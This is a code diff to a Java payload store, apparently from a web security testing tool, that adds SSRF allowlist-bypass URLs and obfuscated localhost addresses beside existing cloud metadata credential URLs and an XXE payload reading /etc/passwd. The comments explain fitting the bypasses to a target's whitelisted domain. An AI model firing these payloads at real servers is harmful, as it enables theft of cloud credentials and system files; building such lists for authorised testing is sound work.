@@ -165,7 +165,16 @@ public final class PayloadStore {
                 "http://0x7f000001/", "http://[::1]/", "http://[::ffff:127.0.0.1]/",
                 "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
                 "http://metadata.google.internal/computeMetadata/v1/",
-                "http://example.com@127.0.0.1/", "http://127.0.0.1#@example.com/", "//127.0.0.1/"));
+                "http://example.com@127.0.0.1/", "http://127.0.0.1#@example.com/", "//127.0.0.1/",
+                // allowlist bypass: put the allowed domain after '#'/%23 (fragment) or before '@' (userinfo).
+                // Replace ALLOWED with the target's whitelisted domain (e.g. systemlog.org).
+                "http://127.1/flag.html%23ALLOWED/", "http://127.0.0.1/%23ALLOWED",
+                "http://127.0.0.1%23ALLOWED", "http://127.0.0.1#ALLOWED",
+                "http://127.0.0.1:80/path%23ALLOWED/", "http://127.0.0.1%23@ALLOWED/",
+                "http://ALLOWED@127.0.0.1/", "http://ALLOWED@127.1/",
+                "http://127.0.0.1.ALLOWED/", "http://ALLOWED.127.0.0.1.nip.io/",
+                // numeric / short-form host obfuscation
+                "http://0177.0.0.1/", "http://0x7f.0.0.1/", "http://127.0.1/"));
 
         s.addGroup("XXE / XML", List.of(
                 "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>",
